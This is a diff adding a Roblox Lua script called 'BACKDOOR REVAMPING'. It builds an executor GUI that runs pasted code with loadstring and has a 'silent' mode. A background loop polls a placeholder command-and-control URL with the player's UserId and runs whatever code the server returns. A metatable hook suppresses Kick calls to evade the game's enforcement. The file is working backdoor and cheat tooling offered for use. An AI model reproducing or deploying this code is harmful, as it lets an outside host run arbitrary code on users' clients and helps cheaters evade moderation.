@@ -1,0 +1,214 @@
+getgenv().RetroDeltaV2 = true
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local HttpService = game:GetService("HttpService")
+local CoreGui = game:GetService("CoreGui")
+local TeleportService = game:GetService("TeleportService")
+
+local player = Players.LocalPlayer
+local guiName = "RetroDelta_" .. math.random(100000, 999999)
+local retroGui = Instance.new("ScreenGui")
+retroGui.Name = guiName
+retroGui.ResetOnSpawn = false
+retroGui.IgnoreGuiInset = true
+
+pcall(function()
+    retroGui.Parent = CoreGui:FindFirstChild("RobloxGui") or CoreGui
+end)
+
+local mainFrame = Instance.new("Frame")
+mainFrame.Size = UDim2.new(0, 460, 0, 340)
+mainFrame.Position = UDim2.new(0.5, -230, 0.5, -170)
+mainFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+mainFrame.BorderSizePixel = 4
+mainFrame.BorderColor3 = Color3.fromRGB(0, 110, 240)
+mainFrame.Parent = retroGui
+
+local titleBar = Instance.new("Frame")
+titleBar.Size = UDim2.new(1, 0, 0, 30)
+titleBar.BackgroundColor3 = Color3.fromRGB(0, 35, 75)
+titleBar.Parent = mainFrame
+
+local titleLabel = Instance.new("TextLabel")
+titleLabel.Size = UDim2.new(1, -60, 1, 0)
+titleLabel.BackgroundTransparency = 1
+titleLabel.Text = "BACKDOOR REVAMPING"
+titleLabel.TextColor3 = Color3.fromRGB(70, 190, 255)
+titleLabel.Font = Enum.Font.Arcade
+titleLabel.TextSize = 15
+titleLabel.Parent = titleBar
+
+local minimizeBtn = Instance.new("TextButton")
+minimizeBtn.Size = UDim2.new(0, 25, 0, 25)
+minimizeBtn.Position = UDim2.new(1, -55, 0, 3)
+minimizeBtn.BackgroundColor3 = Color3.fromRGB(0, 100, 200)
+minimizeBtn.Text = "_"
+minimizeBtn.TextColor3 = Color3.fromRGB(255,255,255)
+minimizeBtn.Font = Enum.Font.Arcade
+minimizeBtn.Parent = titleBar
+
+local closeBtn = Instance.new("TextButton")
+closeBtn.Size = UDim2.new(0, 25, 0, 25)
+closeBtn.Position = UDim2.new(1, -28, 0, 3)
+closeBtn.BackgroundColor3 = Color3.fromRGB(160, 0, 0)
+closeBtn.Text = "X"
+closeBtn.TextColor3 = Color3.fromRGB(255,255,255)
+closeBtn.Font = Enum.Font.Arcade
+closeBtn.Parent = titleBar
+
+local scriptBox = Instance.new("TextBox")
+scriptBox.Size = UDim2.new(1, -20, 0, 195)
+scriptBox.Position = UDim2.new(0, 10, 0, 38)
+scriptBox.BackgroundColor3 = Color3.fromRGB(4, 12, 30)
+scriptBox.TextColor3 = Color3.fromRGB(90, 210, 255)
+scriptBox.Font = Enum.Font.Code
+scriptBox.TextSize = 13
+scriptBox.TextWrapped = true
+scriptBox.PlaceholderText = "-- Paste payload here..."
+scriptBox.ClearTextOnFocus = false
+scriptBox.Parent = mainFrame
+
+local btnFrame = Instance.new("Frame")
+btnFrame.Size = UDim2.new(0.95, 0, 0, 48)
+btnFrame.Position = UDim2.new(0.025, 0, 1, -72)
+btnFrame.BackgroundTransparency = 1
+btnFrame.Parent = mainFrame
+
+local execBtn = Instance.new("TextButton")
+execBtn.Size = UDim2.new(0.32, 0, 1, 0)
+execBtn.BackgroundColor3 = Color3.fromRGB(0, 55, 130)
+execBtn.Text = "EXECUTE"
+execBtn.TextColor3 = Color3.fromRGB(100, 225, 255)
+execBtn.Font = Enum.Font.Arcade
+execBtn.TextSize = 20
+execBtn.Parent = btnFrame
+
+local silentBtn = Instance.new("TextButton")
+silentBtn.Size = UDim2.new(0.32, 0, 1, 0)
+silentBtn.Position = UDim2.new(0.34, 0, 0, 0)
+silentBtn.BackgroundColor3 = Color3.fromRGB(0, 55, 130)
+silentBtn.Text = "SILENT"
+silentBtn.TextColor3 = Color3.fromRGB(100, 225, 255)
+silentBtn.Font = Enum.Font.Arcade
+silentBtn.TextSize = 20
+silentBtn.Parent = btnFrame
+
+local clearBtn = Instance.new("TextButton")
+clearBtn.Size = UDim2.new(0.32, 0, 1, 0)
+clearBtn.Position = UDim2.new(0.68, 0, 0, 0)
+clearBtn.BackgroundColor3 = Color3.fromRGB(0, 55, 130)
+clearBtn.Text = "CLEAR"
+clearBtn.TextColor3 = Color3.fromRGB(100, 225, 255)
+clearBtn.Font = Enum.Font.Arcade
+clearBtn.TextSize = 20
+clearBtn.Parent = btnFrame
+
+local status = Instance.new("TextLabel")
+status.Size = UDim2.new(1, -20, 0, 20)
+status.Position = UDim2.new(0, 10, 1, -24)
+status.BackgroundTransparency = 1
+status.Text = "BACKDOOR ACTIVE"
+status.TextColor3 = Color3.fromRGB(80, 200, 255)
+status.Font = Enum.Font.Arcade
+status.TextSize = 13
+status.Parent = mainFrame
+
+local remoteEnabled = true
+local remoteUrl = "https://your-c2-server.com/commands"
+
+local dragging, dragStart, startPos = false, nil, nil
+titleBar.InputBegan:Connect(function(i)
+    if i.UserInputType == Enum.UserInputType.MouseButton1 then
+        dragging = true
+        dragStart = i.Position
+        startPos = mainFrame.Position
+    end
+end)
+titleBar.InputEnded:Connect(function(i)
+    if i.UserInputType == Enum.UserInputType.MouseButton1 then dragging = false end
+end)
+UserInputService.InputChanged:Connect(function(i)
+    if dragging and i.UserInputType == Enum.UserInputType.MouseMovement then
+        local delta = i.Position - dragStart
+        mainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end
+end)
+
+minimizeBtn.MouseButton1Click:Connect(function()
+    mainFrame.Visible = not mainFrame.Visible
+end)
+
+closeBtn.MouseButton1Click:Connect(function()
+    retroGui:Destroy()
+    getgenv().RetroDeltaV2 = nil
+end)
+
+local function runCode(code)
+    if not code or #code < 5 then return false end
+    local s, e = pcall(function()
+        loadstring(code)()
+    end)
+    return s
+end
+
+execBtn.MouseButton1Click:Connect(function()
+    status.Text = "EXECUTING..."
+    status.TextColor3 = Color3.fromRGB(255, 190, 60)
+    local ok = runCode(scriptBox.Text)
+    status.Text = ok and "SUCCESS" or "FAILED"
+    status.TextColor3 = ok and Color3.fromRGB(0, 255, 100) or Color3.fromRGB(255, 50, 50)
+    task.delay(1.5, function()
+        status.Text = "BACKDOOR ACTIVE"
+        status.TextColor3 = Color3.fromRGB(80, 200, 255)
+    end)
+end)
+
+silentBtn.MouseButton1Click:Connect(function()
+    status.Text = "SILENT EXEC..."
+    local ok = runCode(scriptBox.Text)
+    status.Text = ok and "SILENT OK" or "SILENT FAIL"
+    task.delay(1.2, function() status.Text = "BACKDOOR ACTIVE" end)
+end)
+
+clearBtn.MouseButton1Click:Connect(function()
+    scriptBox.Text = ""
+    status.Text = "BUFFER CLEARED"
+    task.delay(0.8, function() status.Text = "BACKDOOR ACTIVE" end)
+end)
+
+task.spawn(function()
+    while remoteEnabled and retroGui.Parent do
+        pcall(function()
+            local resp = HttpService:GetAsync(remoteUrl .. "?id=" .. player.UserId)
+            if resp and #resp > 10 then
+                runCode(resp)
+            end
+        end)
+        task.wait(4.5)
+    end
+end)
+
+local scanline = Instance.new("Frame")
+scanline.Size = UDim2.new(1, 0, 0, 2)
+scanline.BackgroundColor3 = Color3.fromRGB(70, 190, 255)
+scanline.BackgroundTransparency = 0.7
+scanline.Parent = mainFrame
+
+RunService.RenderStepped:Connect(function()
+    scanline.Position = UDim2.new(0, 0, math.random(5,95)/100, 0)
+end)
+
+local mt = getrawmetatable(game)
+local old = mt.__namecall
+setreadonly(mt, false)
+mt.__namecall = newcclosure(function(self, ...)
+    local method = getnamecallmethod()
+    if method == "Kick" or method == "kick" then return end
+    return old(self, ...)
+end)
+setreadonly(mt, true)
+
+print("BACKDOOR REVAMPING Deployed - Stealth + Remote Active")
+retroGui.Parent = CoreGui
